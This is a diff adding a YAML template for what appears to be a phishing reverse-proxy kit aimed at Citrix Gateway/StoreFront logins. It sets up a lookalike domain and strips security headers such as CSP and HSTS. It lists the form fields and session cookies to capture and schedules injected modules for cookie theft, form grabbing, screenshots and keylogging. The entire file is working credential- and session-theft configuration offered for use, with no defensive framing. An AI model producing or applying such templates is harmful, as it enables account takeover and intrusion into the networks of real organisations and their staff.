@@ -1,0 +1,52 @@
+name: Citrix Gateway
+description: Citrix Gateway/StoreFront login credential and session capture
+type: proxy
+version: "1.0"
+
+target:
+  domains:
+    - "citrix.{company}.com"
+    - "gateway.{company}.com"
+
+proxy:
+  phishing_domain: "citrix-gw.{operator_domain}"
+  ssl: auto
+  strip_headers:
+    - content-security-policy
+    - x-frame-options
+    - strict-transport-security
+  inject_point: before_body_close
+
+capture:
+  credentials:
+    - selector: "input#Login"
+      label: username
+    - selector: "input#passwd"
+      label: password
+    - selector: "input[name='login']"
+      label: username
+    - selector: "input[name='passwd']"
+      label: password
+    - selector: "input[name='LoginType']"
+      label: login_type
+  tokens:
+    - cookie: "NSC_*"
+    - cookie: "CtxsAuthId"
+    - cookie: "ASP.NET_SessionId"
+    - cookie: "CsrfToken"
+    - cookie: "CtxsPluginAssistantState"
+    - header: "Authorization"
+
+hook:
+  auto_modules:
+    - recon/fingerprint
+    - creds/form_grabber
+    - creds/cookie_steal
+  delayed_modules:
+    - delay: 60
+      module: spy/screenshot
+    - delay: 300
+      module: creds/keylogger
+  conditional_modules:
+    - condition: "document.querySelector('#protocolHandler, .storeapp')"
+      module: cloud/citrix_enum
